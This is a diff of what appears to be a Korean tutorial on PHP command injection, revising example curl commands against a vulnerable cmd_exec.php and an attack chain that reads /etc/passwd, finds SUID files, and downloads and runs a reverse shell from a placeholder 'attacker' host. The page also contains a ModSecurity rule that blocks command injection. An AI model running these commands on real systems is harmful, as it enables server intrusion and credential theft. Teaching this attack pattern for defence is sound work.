@@ -88,8 +88,8 @@ http://192.0.2.182/cmd_exec.php
 # GET 방식
 curl "http://192.0.2.182/cmd_exec.php?cmd=id"
 
-# POST 방식
-curl -X POST -d "cmd=cat /etc/passwd" http://192.0.2.182/cmd_exec.php
+# 공백 등이 든 명령 (위 취약 코드는 $_GET만 읽으므로 -G로 URL 인코딩해 GET으로 보냄)
+curl -G --data-urlencode "cmd=cat /etc/passwd" http://192.0.2.182/cmd_exec.php
 ```
 
 [⬆ 목차로 돌아가기](#목차)
@@ -111,7 +111,7 @@ curl -X POST -d "cmd=cat /etc/passwd" http://192.0.2.182/cmd_exec.php
 ```
 1. cmd_exec.php?cmd=id                          → apache 권한 확인
 2. cmd_exec.php?cmd=find / -perm -4000          → SUID 파일 탐색
-3. cmd_exec.php?cmd=curl http://attacker/shell   → 리버스 셸 다운로드
+3. cmd_exec.php?cmd=curl -o /tmp/shell http://attacker/shell  → 리버스 셸 다운로드
 4. cmd_exec.php?cmd=chmod +x /tmp/shell && /tmp/shell  → 실행
 5. 리버스 셸에서 권한 상승 시도
 ```
@@ -194,6 +194,6 @@ SecRule ARGS "@rx [;|`$()]" "id:1001,deny,status:403,msg:'Command Injection atte
 
 **작성일**: 2026-07-02
 
-**마지막 업데이트**: 2026-12-14
+**마지막 업데이트**: 2026-12-21
 
 © 2026 siasia86. Licensed under CC BY 4.0.
